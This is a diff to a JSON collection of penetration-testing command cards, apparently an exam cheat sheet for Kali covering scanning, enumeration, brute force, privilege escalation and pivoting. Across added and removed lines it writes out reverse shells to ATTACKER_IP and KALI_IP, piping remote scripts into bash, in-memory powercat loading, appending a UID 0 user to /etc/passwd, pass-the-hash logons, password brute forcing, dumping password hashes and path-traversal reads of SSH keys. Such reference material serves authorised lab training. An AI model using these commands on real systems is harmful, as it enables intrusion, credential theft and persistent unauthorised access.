@@ -443,8 +443,8 @@
     "explanation": "Full TCP sweep of EVERY assigned host into one file — one scan, one XML, and one import that fills in all your hosts at once"
    },
    {
-    "cmd": "mkdir -p scans && sudo nmap -Pn -p- --min-rate 1000 -oA scans/alltcp $IP >/dev/null; ports=$(grep -E '^[0-9]+/tcp[[:space:]]+open[[:space:]]' scans/alltcp.nmap | cut -d/ -f1 | paste -sd,); if [ -z \"$ports\" ]; then echo \"NO open TCP ports parsed - check the scan finished and the host is reachable\"; else echo \"OPEN PORTS: $ports\"; fi",
-    "explanation": "Re-runs the scan quietly and prints a comma-separated list of the OPEN ports, ready to paste into the -p of the next step"
+    "cmd": "ports=$(grep -E '^[0-9]+/tcp[[:space:]]+open[[:space:]]' scans/alltcp.nmap | cut -d/ -f1 | sort -un | paste -sd,); [ -z \"$ports\" ] && echo 'NO open TCP ports parsed - check the scan finished' || echo \"OPEN PORTS: $ports\"",
+    "explanation": "Reads the scan you just ran and prints the open ports comma-separated, ready to paste into -p on the next card. Does not scan again"
    }
   ],
   "expected": "A PORT/STATE/SERVICE/REASON table listing only the ports that responded, and files scans/alltcp.{nmap,gnmap,xml}. The extraction command prints \"OPEN PORTS: 22,80,445\" or an explicit message when nothing was open.",
@@ -470,40 +470,12 @@
   ],
   "alternatives": [
    {
-    "cmd": "nc -nvv -w 1 -z $IP 3388-3390",
-    "explanation": "A netcat range check when nmap is unavailable. -u -z for UDP, where no reply does not mean closed"
-   },
-   {
     "cmd": "mkdir -p scans && nmap -Pn --reason -p- -sT --min-rate 5000 $IP -oA scans/alltcp-connect",
     "explanation": "Full TCP connect scan — use when SYN scanning is unavailable (no root) or gives inconsistent results"
    },
    {
-    "cmd": "mkdir -p scans && sudo nmap -Pn --reason -p- --min-rate 10000 -oA scans/alltcp $IP",
-    "explanation": "The fast variant",
-    "note": "Aggressive for a VPN: at this rate nmap will drop probes and silently miss open ports. Use it for a first look under time pressure, then confirm with the reliable scan above."
-   },
-   {
     "cmd": "mkdir -p scans && rustscan -a $IP --ulimit 5000 -- -sCV -oA scans/rustscan",
     "explanation": "RustScan finds the open ports quickly and hands them to nmap for -sCV in one pass"
-   },
-   {
-    "cmd": "mkdir -p scans && masscan -p1-65535 $IP --rate=1000 -oG scans/masscan.txt",
-    "explanation": "masscan over the full range",
-    "note": "Rarely worth it against a single host — it is built for large ranges, and its results still need confirming with nmap."
-   },
-   {
-    "cmd": "nmap -Pn -p 445,3389,5985,80 --reason $IP",
-    "explanation": "Quick probe of the ports that matter most, when you need an answer immediately"
-   },
-   {
-    "cmd": "ping -c2 -W2 $IP; nc -zvw3 $IP 445 2>&1 | tail -1",
-    "explanation": "Reachability check from two angles",
-    "note": "Neither failing proves the host is down: ICMP is often filtered and 445 may simply be closed. Read this alongside the route check in step 1."
-   },
-   {
-    "cmd": "mkdir -p scans && sudo nmap -Pn -p- --min-rate 1000 -oA scans/alltcp $IP",
-    "explanation": "The same sweep, written for one host — append your other assigned IPs to the end of the line to cover them all in one file",
-    "note": "Passing every assigned address to a single nmap run is the faster path and produces one XML the nmap import can read in one go."
    }
   ],
   "links": [
@@ -589,8 +561,8 @@
     "explanation": "Maps the version nmap found to scored CVEs with links, in one pass. Needs internet from Kali; searchsploit is the offline equivalent"
    },
    {
-    "cmd": "nmap --script-help \"<SCRIPT>\" && grep \"\\\"vuln\\\"\" /usr/share/nmap/scripts/script.db",
-    "explanation": "Read what a script does and list the whole vuln category before running it. NSE is allowed where Nessus is not"
+    "cmd": "grep '\"vuln\"' /usr/share/nmap/scripts/script.db | cut -d'\"' -f2",
+    "explanation": "Lists every script in the vuln category (module 02). NSE is the vulnerability scanner the course teaches and the exam allows; Nessus and OpenVAS are not"
    },
    {
     "cmd": "sudo nmap -O --osscan-guess $IP",
@@ -604,11 +576,6 @@
    {
     "cmd": "nmap -Pn --reason --script=banner -p <PORTS> $IP",
     "explanation": "Grabs raw banners where -sCV could not identify the service"
-   },
-   {
-    "cmd": "mkdir -p scans && nmap -Pn -sCV -p <PORTS> -oA scans/targeted $IP >/dev/null; awk '/^[0-9]+\\/tcp[ \\t]+open[ \\t]/{ $1=\"\"; $2=\"\"; $3=\"\"; sub(/^[ \\t]+/,\"\"); if (length($0)>3) print }' scans/targeted.nmap | sort -u | while IFS= read -r v; do echo \"== $v\"; searchsploit $(echo \"$v\" | awk '{print $1, $2}') 2>/dev/null | sed -n '1,6p'; done",
-    "explanation": "Scans, extracts each service version, and queries SearchSploit for each one",
-    "note": "Rewritten: the previous version kept --reason in the same command it parsed. --reason inserts a REASON column between STATE and SERVICE, which shifted every field and fed the service name into SearchSploit instead of the product version. This version drops --reason from the parsed scan and reads the saved .nmap file."
    }
   ],
   "links": [
@@ -1402,14 +1369,8 @@
     "explanation": "Non-interactive listing of the FTP root through curl"
    },
    {
-    "cmd": "put test.txt",
-    "explanation": "Inside the session: try to upload a file to find out whether the directory is writable",
-    "note": "Run inside an open FTP session, not in your shell. A writable directory only helps if you know what reads or serves it."
-   },
-   {
-    "cmd": "binary",
-    "explanation": "Inside the session: switch to binary mode before pulling executables or archives",
-    "note": "Run inside an open FTP session. Forgetting this corrupts every binary you download."
+    "cmd": "ftp -n $IP <<< $'user anonymous anonymous\\nbinary\\nput test.txt\\nls\\nquit'",
+    "explanation": "Anonymous write test in one shot: a file that lands in the listing means you can upload a shell if the FTP root is also served by the web server"
    },
    {
     "cmd": "find . -name '*.txt' -o -name '*.conf' -o -name '*.bak' -o -name '*.zip' 2>/dev/null",
@@ -1519,11 +1480,6 @@
    {
     "cmd": "ssh -i id_rsa user@$IP",
     "explanation": "Use a private key you have found. The key file must not be readable by anyone else or the client refuses it"
-   },
-   {
-    "cmd": "gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-files.txt -x txt,pub,key,bak | grep -i ssh",
-    "explanation": "Look through a web service on the same host for exposed key material such as id_rsa or authorized_keys",
-    "note": "This searches a web server, so it only makes sense if the host is also serving HTTP."
    },
    {
     "cmd": "hydra -l <user> -P /usr/share/wordlists/rockyou.txt ssh://$IP -t 4",
@@ -1752,10 +1708,6 @@
     "explanation": "Zone transfer through dnsrecon: it tries every nameserver it finds rather than the one you guessed"
    },
    {
-    "cmd": "host '<DOMAIN>'; host www.'<DOMAIN>'; nslookup -type=TXT info.'<DOMAIN>' $IP",
-    "explanation": "Forward lookups and a TXT record straight off the server. TXT is where SPF, verification strings and the occasional credential sit"
-   },
-   {
     "cmd": "for h in $(cat /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt); do host $h.'<DOMAIN>'; done | grep -v 'not found'",
     "explanation": "Subdomain brute force with nothing but host, when dnsrecon is refused or you want to control the list"
    },
@@ -1764,16 +1716,8 @@
     "explanation": "The same brute force done properly - faster, and it reports the record type as well as the name"
    },
    {
-    "cmd": "host -t mx '<DOMAIN>'; host -t txt '<DOMAIN>'; host -t ns '<DOMAIN>'",
-    "explanation": "Record types one at a time - mail, text and nameserver records name hosts the zone transfer may not"
-   },
-   {
-    "cmd": "dnsrecon -d '<DOMAIN>' -t std && dnsenum '<DOMAIN>'",
-    "explanation": "Two broader sweeps when the manual lookups and the zone transfer both come up short"
-   },
-   {
-    "cmd": "for ip in $(seq 1 254); do host 10.0.0.$ip; done | grep -v \"not found\"",
-    "explanation": "Reverse lookups across the range: PTR records name roles that the forward zone does not"
+    "cmd": "dnsrecon -r $SUBNET -n $IP",
+    "explanation": "Reverse sweep of the target's /24 through its own DNS server - names for every host it knows about"
    },
    {
     "cmd": "dig any @$IP domain.local",
@@ -2106,18 +2050,6 @@
     "explanation": "WHEN vhost fuzzing found a name: the default site and a virtual host are different applications, and a vhost with no DNS record is reachable no other way"
    },
    {
-    "cmd": "nikto -h <PROTO>://$IP:<PORT> -Tuning 123bde -maxtime 600 -nointeractive",
-    "explanation": "WHEN the standard scan found nothing and you have time: interesting files, misconfigurations, disclosure, software ID, RFI and admin consoles. Never add 6 - that bucket is denial of service"
-   },
-   {
-    "cmd": "nikto -h <PROTO>://$IP:<PORT> -id '<USER>:<PASS>' -maxtime 300 -nointeractive",
-    "explanation": "WHEN you hold a credential: the authenticated surface is a different scan, and this is the cheapest way to see it"
-   },
-   {
-    "cmd": "mkdir -p scans && whatweb http://$IP | tee scans/whatweb.txt; gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -x php,txt,html,bak,conf -o scans/dirs.txt -t 50 --no-error",
-    "explanation": "Fingerprint plus a directory and file brute force with backup extensions, saved to scans/"
-   },
-   {
     "cmd": "mkdir -p scans && gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-files.txt -x php,html,txt,bak,old,asp,aspx,jsp -o scans/gobuster-files.txt -t 50",
     "explanation": "File brute force with extensions - the pass that catches hidden scripts and .bak copies"
    },
@@ -2133,14 +2065,6 @@
    {
     "cmd": "curl -s http://$IP/ | grep -iE 'href|src|action|comment|<!--'",
     "explanation": "Read the page source for comments, hidden links and JavaScript files"
-   },
-   {
-    "cmd": "curl -s http://$IP/robots.txt",
-    "explanation": "robots.txt on its own, for paths the site deliberately hides"
-   },
-   {
-    "cmd": "curl -s http://$IP/sitemap.xml",
-    "explanation": "sitemap.xml on its own, for the application's structure"
    }
   ],
   "conditional": {
@@ -2797,14 +2721,6 @@
     "explanation": "Which dialects and whether signing is required - signing off is what makes a relay possible later"
    },
    {
-    "cmd": "nmap -v -p 139,445 --script smb-os-discovery $IP -oG scans/smb.txt",
-    "explanation": "OS, domain and NetBIOS name before authentication. Needs SMBv1, which modern Windows disables - an empty result is the protocol, not the host"
-   },
-   {
-    "cmd": "net view \\\\\\\\<HOST> /all",
-    "explanation": "Share list from a Windows host using nothing but the built-in client - works when smbclient has no route"
-   },
-   {
     "cmd": "sudo nbtscan -r $SUBNET",
     "explanation": "NetBIOS sweep across the subnet - names and logged-on users, and it finds hosts that ignore ping"
    },
@@ -3319,15 +3235,6 @@
     "explanation": "Interactive MSSQL client with the sa password. sa is a SQL login, so do not force integrated Windows authentication - that switches to NTLM and fails. A domain SQL login is the variant shown in the second half of the line"
    },
    {
-    "cmd": "mysql -h $IP -u root -p",
-    "explanation": "Interactive MySQL login as root - try an empty password first"
-   },
-   {
-    "cmd": "mysql -h $IP -u root -e 'show databases; select user,authentication_string from mysql.user;'",
-    "explanation": "If root login works, list the databases and pull the user table and password hashes immediately",
-    "note": "Hashes recovered here are worth cracking mainly because the password is often reused for a system account."
-   },
-   {
     "cmd": "EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; EXEC xp_cmdshell 'whoami';",
     "explanation": "Inside an MSSQL session: enable and use the command-execution stored procedure",
     "note": "Run inside a database session, not in your shell. It needs administrative rights on the instance and it changes server configuration, so note it in your report."
@@ -3422,10 +3329,6 @@
    }
   ],
   "alternatives": [
-   {
-    "cmd": "nmap -sU -p 623 --script ipmi-version $IP",
-    "explanation": "IPMI on a baseboard controller. The 2.0 hash disclosure needs a tool that is not installed here, so treat this as identification"
-   },
    {
     "cmd": "nmap -Pn --script oracle-brute --script-args oracle-brute.sid=XE -p 1521 $IP",
     "explanation": "Credential attack once the SID is known — substitute the SID you recovered for XE"
@@ -3758,8 +3661,8 @@
     "explanation": "Pre-authentication identity leak - hostname, NetBIOS and DNS domain, and the Windows build - plus the encryption level"
    },
    {
-    "cmd": "xfreerdp /v:$IP /u:user /p:password /clipboard /cert-ignore /dynamic-resolution",
-    "explanation": "Interactive logon with a credential, with the clipboard enabled and the certificate warning suppressed"
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution +clipboard",
+    "explanation": "The installed client is xfreerdp3; /cert:ignore replaces the old /cert-ignore. Try every credential you hold here - RDP is a shell with a desktop"
    }
   ],
   "links": [
@@ -3822,12 +3725,8 @@
     "explanation": "Read the exploit first: confirm it targets your exact version and platform, and see what you have to edit. A blind run can crash a scored machine"
    },
    {
-    "cmd": "clip whoami /all",
-    "explanation": "Copies a command to your clipboard so you can paste it into the RDP session, which is handy when only outbound clipboard works"
-   },
-   {
-    "cmd": "xfreerdp /v:$IP /u:admin /pth:<NTLM_HASH> /clipboard /cert-ignore",
-    "explanation": "Pass-the-hash logon, which depends on the target allowing restricted administrative logon"
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /pth:'<NTHASH>' /cert:ignore",
+    "explanation": "Pass the hash over RDP - works only when Restricted Admin mode is enabled on the target"
    },
    {
     "cmd": "nmap -Pn --reason --script rdp-vuln-ms12-020 -p 3389 $IP",
@@ -3840,9 +3739,8 @@
     "note": "Needs nxc_plus installed; see its own card."
    },
    {
-    "cmd": "crowbar -b rdp -s $IP/32 -u admin -C /usr/share/wordlists/rockyou.txt -n 1",
-    "explanation": "RDP password brute force. Last resort only",
-    "note": "Fastest way to lock out the account you need. Keep the thread count at one, and prefer finding the password elsewhere."
+    "cmd": "hydra -L users.txt -p '<PASS>' rdp://$IP -t 1 -W 3",
+    "explanation": "One password against a user list, single thread - RDP locks accounts fast; nxc rdp does the same check per credential"
    }
   ],
   "ports": [
@@ -4895,7 +4793,8 @@
     "explanation": "A .ppk from a Windows box is not an OpenSSH key until you convert it"
    }
   ],
-  "priority": 27
+  "priority": 27,
+  "install": "puttygen is not installed: sudo apt install putty-tools before the exam, for converting a found .ppk key to OpenSSH format."
  },
  {
   "id": "v6-exp-mail",
@@ -5359,10 +5258,6 @@
    {
     "cmd": "rsync -av ./payload rsync://$IP/'<MODULE>'/",
     "explanation": "Test write. A module exporting a home directory lets you place authorized_keys; one exporting a webroot takes a shell"
-   },
-   {
-    "cmd": "rsync -av -e \"ssh -p 873\" '<USER>'@$IP:/etc/shadow ./",
-    "explanation": "Only when the daemon is rsync over SSH rather than the bare protocol - the two look alike in a scan"
    }
   ],
   "expected": "The listing prints a permission, size, date and name per entry. A pull prints each file then a sent/received byte summary. A refused write prints ERROR: module is read only. A wrong module name prints Unknown module.",
@@ -9048,14 +8943,6 @@
   "interpretation": "Treat /etc/passwd as the map rather than the prize: the accounts with real shells and home directories at the bottom of the file are the ones whose keys, history and dotfiles are worth requesting next. Path guessing is where the time goes, so cut it down - the web root from a server error, a phpinfo page or the Apache configuration tells you where the application lives, which turns a dozen config.php guesses into one request. Read a failure for what it is: an empty response can mean the file does not exist, that it exists and the web user cannot read it, or that your traversal depth is wrong, and only the error text or a successful read of a neighbouring file distinguishes them. Specifically, /etc/shadow failing is expected because it is root-only, and that failure says nothing about your access. If you do get a config file with database credentials, do not stop at the database - try that password against SSH and against every user you saw in /etc/passwd, because credential reuse is the intended route on a large share of these machines.",
   "alternatives": [
    {
-    "cmd": "curl -s 'http://$IP/index.php?page=../../../../../../Windows/System32/drivers/etc/hosts'",
-    "explanation": "The Windows equivalent of /etc/passwd - it always exists and proves the traversal"
-   },
-   {
-    "cmd": "curl -s 'http://$IP/index.php?page=..\\..\\..\\..\\inetpub\\wwwroot\\web.config'",
-    "explanation": "IIS keeps connection strings in web.config. Try both slash directions: the filter often blocks only one"
-   },
-   {
     "cmd": "curl http://$IP/page.php?file=../../../home/<USER>/.ssh/id_rsa",
     "explanation": "SSH private key — instant shell if found (try each user from /etc/passwd)",
     "note": "<USER> comes from /etc/passwd. A readable private key is an immediate shell, but check the key is not passphrase-protected before celebrating - and try id_ecdsa and id_ed25519 as well."
@@ -12740,8 +12627,8 @@
   "description": "Set up your listener FIRST, then trigger the reverse shell. Always try multiple payload types if one doesn't work.",
   "commands": [
    {
-    "cmd": "nc -lvnp 443",
-    "explanation": "Listener first, every time. Binding 443 is privileged, so prefix this with sudo or you get Permission denied"
+    "cmd": "sudo nc -lvnp 443",
+    "explanation": "Listener first, every time. 443 is a privileged port, hence the sudo - and it is the port most likely to be allowed out"
    },
    {
     "cmd": "bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1",
@@ -12829,11 +12716,11 @@
   ],
   "alternatives": [
    {
-    "cmd": "powershell -c \"irm -uri http://<KALI_IP>/powercat.ps1 | iex; powercat -c <KALI_IP> -p 4444 -e cmd.exe\"",
-    "explanation": "In-memory reverse shell: nothing is written to disk, which is what gets past most of the AV you will meet"
+    "cmd": "cp /usr/share/powershell-empire/empire/server/data/module_source/management/powercat.ps1 . && sudo python3 -m http.server 80",
+    "explanation": "Kali's copy of powercat, served from the current directory. Then on the target: powershell -c \"irm http://<KALI_IP>/powercat.ps1 | iex; powercat -c <KALI_IP> -p 443 -e cmd.exe\" - in memory, nothing on disk"
    },
    {
-    "cmd": "rlwrap nc -lvnp 443",
+    "cmd": "sudo rlwrap nc -lvnp 443",
     "explanation": "The same listener wrapped in readline, so you get arrow keys and command history before you have a real TTY",
     "note": "rlwrap and the stty upgrade dance on the shell-stabilisation card interact badly; pick one."
    },
@@ -13227,7 +13114,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Callback received, or an NTLMv2 hash captured by Responder - carry the shell or the hash onward. Record it in Evidence."
+    "when": "Callback received, or an NTLMv2 hash captured by your smbserver listener - carry the shell or the hash onward. Record it in Evidence."
    },
    {
     "set": "done_none",
@@ -13252,7 +13139,7 @@
   "conditional": {
    "when": "the scenario indicates a user is being simulated - a mail service that accepts messages, a page or brief describing a user who opens attachments, or a host that authenticates outbound"
   },
-  "install": "swaks may not be present on a minimal Kali install - check with `which swaks` before you need it. Responder is stock."
+  "install": "swaks may not be present on a minimal Kali install - check with `which swaks` before you need it."
  },
  {
   "id": "v3-lpe-0",
@@ -13485,8 +13372,8 @@
     "explanation": "Run this first. It answers the four questions that solve most Linux boxes - sudo rules, SUID binaries, capabilities, cron, loopback listeners, real shell users - in about five seconds, before any script has finished"
    },
    {
-    "cmd": "python3 -m http.server 80",
-    "explanation": "[KALI] Serve the script directory over HTTP so the target can fetch it. Run it from the folder that actually holds linpeas.sh, for example cd /home/mark/evil && python3 -m http.server 80",
+    "cmd": "sudo python3 -m http.server 80",
+    "explanation": "On Kali, in the directory holding linpeas.sh (cp /usr/share/peass/linpeas/linpeas.sh .). Port 80 needs sudo",
     "note": "Port 80 needs root on Kali, or pick a high port and change the URL in the download command to match."
    },
    {
@@ -13594,10 +13481,6 @@
    },
    {
     "cmd": "curl http://ATTACKER_IP/lse.sh | bash",
-    "explanation": null
-   },
-   {
-    "cmd": "curl http://ATTACKER_IP/linpeas.sh | bash -s -- -a 2>&1 | tee linpeas.txt",
     "explanation": null
    }
   ],
@@ -14175,8 +14058,8 @@
     "note": "Not every system still accepts an MD5-crypt hash from its login stack. If su rejects it, the hash format is the first thing to suspect."
    },
    {
-    "cmd": "echo 'hacker:$1$xyz$hash:0:0:root:/root:/bin/bash' >> /etc/passwd",
-    "explanation": "Append a UID 0 account to a writable /etc/passwd. Replace the hash field with the one you just generated, then su to the new user",
+    "cmd": "echo \"hacker:$(openssl passwd -1 password123):0:0:root:/root:/bin/bash\" >> /etc/passwd && su hacker",
+    "explanation": "Only if /etc/passwd is writable: appends a UID 0 user with the hash generated inline, then switches to it (password123)",
     "note": "This edits a live system file. The line as written carries a placeholder hash, so substitute the real one or the account will have no usable password. Back the file up first, and note that this is loud and irreversible if you fumble the redirect - a single > instead of >> truncates /etc/passwd and breaks the box."
    },
    {
@@ -14273,14 +14156,6 @@
    }
   ],
   "alternatives": [
-   {
-    "cmd": "sudo tcpdump -i lo -A | grep -i pass",
-    "explanation": "Credentials crossing loopback in cleartext - a local service talking to another is not encrypted"
-   },
-   {
-    "cmd": "crunch 6 6 -t Lab%%% > pat.txt",
-    "explanation": "Build a pattern wordlist when you have found the shape of a password rather than the password"
-   },
    {
     "cmd": "python3 -c 'import os;os.setuid(0);os.system(\"/bin/bash\")'",
     "explanation": "What you run once you know python3 carries cap_setuid: set UID 0, then exec a shell",
@@ -14514,6 +14389,13 @@
     "cmd": "./chisel client ATTACKER_IP:8000 R:8080:127.0.0.1:8080",
     "explanation": "Chisel client on the target, dialling back to your listener and forwarding the internal port to it",
     "note": "Runs on the target, so the binary has to get there first and be the right architecture. ATTACKER_IP must be reachable outbound from the target."
+   }
+  ],
+  "install": "chisel is not on this Kali: download the Linux and Windows release binaries from https://github.com/jpillora/chisel before the exam. ligolo-ng IS installed (ligolo-proxy / ligolo-agent) and is what PEN-200 teaches - the pivoting reference card has the full recipe.",
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "why": "ligolo-ng, the installed pivot tool, step by step"
    }
   ]
  },
@@ -15577,8 +15459,8 @@
     "note": "Some current login stacks reject MD5-crypt. If su refuses the new account despite the right password, the hash format is the first thing to change - a yescrypt or SHA-512 hash from the target's own openssl or mkpasswd is the fallback."
    },
    {
-    "cmd": "echo 'hacker:$1$xyz$hashedvalue:0:0:root:/root:/bin/bash' >> /etc/passwd",
-    "explanation": "Append a UID 0 account to a writable /etc/passwd. Replace the hash field with the one you generated, then su to it",
+    "cmd": "echo \"hacker:$(openssl passwd -1 Password123):0:0:root:/root:/bin/bash\" >> /etc/passwd && su hacker",
+    "explanation": "Writable /etc/passwd: a UID 0 user with the hash generated inline, then su to it",
     "note": "The hash in this line is a placeholder, so substitute your real one or the account will have no usable password. This writes to a live system file: a single > instead of >> truncates /etc/passwd and breaks the box, so copy it first."
    },
    {
@@ -16317,7 +16199,7 @@
    },
    {
     "cmd": "certutil -urlcache -f http://<KALI_IP>/winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
-    "explanation": "Download winPEAS to a writable path. On Kali it is at /usr/share/peass/winpeas/winPEASx64.exe - serve that directory with python3 -m http.server 80"
+    "explanation": "On the target. Serve it from Kali first: cp /usr/share/peass/winpeas/winPEASx64.exe . && sudo python3 -m http.server 80"
    },
    {
     "cmd": "start /b C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt 2>&1",
@@ -16723,7 +16605,8 @@
     "explanation": "Restart the service to execute your payload as its account",
     "note": "Needs permission to stop/start it, or a reboot you can trigger."
    }
-  ]
+  ],
+  "install": "accesschk.exe is not on this Kali or on the target - get Sysinternals AccessChk from Microsoft before the exam and transfer it. The PowerShell and wmic alternatives below need nothing transferred."
  },
  {
   "id": "v3-sa-39",
@@ -16836,7 +16719,8 @@
     "cmd": "C:\\Windows\\Temp\\SweetPotato.exe -e EfsRpc -p C:\\Windows\\Temp\\rev.exe",
     "explanation": "SweetPotato with the EfsRpc technique - another variant to try"
    }
-  ]
+  ],
+  "install": "PrintSpoofer, GodPotato and SweetPotato are not on this Kali - download the release binaries from GitHub before the exam and serve them with python3 -m http.server. Pick by OS: PrintSpoofer for Server 2016-2019 / Win10, GodPotato for anything newer."
  },
  {
   "id": "v3-sa-40",
@@ -17302,8 +17186,8 @@
     "explanation": "Full systeminfo dump when you need the complete hotfix list and environment"
    },
    {
-    "cmd": "python3 windows-exploit-suggester.py --database 2024-01-01-mssb.xlsx --systeminfo sysinfo.txt",
-    "explanation": "WES-NG on Kali: match the saved systeminfo against the vulnerability database",
+    "cmd": "python3 wes.py sysinfo.txt -i \"Elevation of Privilege\" --exploits-only",
+    "explanation": "wesng on Kali against the saved systeminfo - privesc CVEs with public exploits only",
     "note": "Run on Kali against a systeminfo you exported; keep the WES database current."
    },
    {
@@ -17311,7 +17195,8 @@
     "explanation": "Transfer and run the chosen kernel exploit",
     "note": "A kernel exploit can blue-screen the box; use a tested build and expect you may need a revert."
    }
-  ]
+  ],
+  "install": "windows-exploit-suggester and wesng are not on this Kali: git clone https://github.com/bitsadmin/wesng (python3 wes.py --update, then wes.py sysinfo.txt). Set it up before the exam."
  },
  {
   "id": "v3-sa-42d",
@@ -17424,7 +17309,14 @@
   ],
   "conditional": {
    "when": "netstat shows a service listening on 127.0.0.1 that is not reachable from outside and looks worth attacking"
-  }
+  },
+  "install": "chisel is not on this Kali: download the Linux and Windows release binaries from https://github.com/jpillora/chisel before the exam. ligolo-ng IS installed (ligolo-proxy / ligolo-agent) and is what PEN-200 teaches - the pivoting reference card has the full recipe.",
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "why": "ligolo-ng, the installed pivot tool, step by step"
+   }
+  ]
  },
  {
   "id": "v3-wpe-1",
@@ -17967,7 +17859,8 @@
     "explanation": "RoguePotato - Server 2019; redirects the OXID resolver through your attacker IP",
     "note": "Needs ATTACKER_IP reachable from the target and a redirector/socat on your side."
    }
-  ]
+  ],
+  "install": "PrintSpoofer, GodPotato and SweetPotato are not on this Kali - download the release binaries from GitHub before the exam and serve them with python3 -m http.server. Pick by OS: PrintSpoofer for Server 2016-2019 / Win10, GodPotato for anything newer."
  },
  {
   "id": "v3-wpe-10",
@@ -18247,7 +18140,14 @@
   ],
   "conditional": {
    "when": "netstat shows a service listening only on 127.0.0.1 that is worth attacking and not reachable from outside"
-  }
+  },
+  "install": "chisel is not on this Kali: download the Linux and Windows release binaries from https://github.com/jpillora/chisel before the exam. ligolo-ng IS installed (ligolo-proxy / ligolo-agent) and is what PEN-200 teaches - the pivoting reference card has the full recipe.",
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "why": "ligolo-ng, the installed pivot tool, step by step"
+   }
+  ]
  },
  {
   "id": "v3-wpe-13",
@@ -18260,8 +18160,8 @@
     "explanation": "Export systeminfo to a file for offline analysis on Kali"
    },
    {
-    "cmd": "python3 windows-exploit-suggester.py --database 2024-01-01-mssb.xlsx --systeminfo sysinfo.txt",
-    "explanation": "Run WES-NG against the saved systeminfo to list applicable CVEs"
+    "cmd": "python3 wes.py sysinfo.txt -i \"Elevation of Privilege\" --exploits-only",
+    "explanation": "wesng, on Kali, against the systeminfo you copied back. Lists only privesc CVEs that have public exploits"
    },
    {
     "cmd": "wmic qfe list brief",
@@ -18344,7 +18244,8 @@
     "explanation": "Run the kernel exploit",
     "note": "Common ones here are old (MS16-032, MS15-051); a kernel exploit can crash the box, so expect a possible revert."
    }
-  ]
+  ],
+  "install": "windows-exploit-suggester and wesng are not on this Kali: git clone https://github.com/bitsadmin/wesng (python3 wes.py --update, then wes.py sysinfo.txt). Set it up before the exam."
  },
  {
   "id": "v3-sa-postwin-standalone",
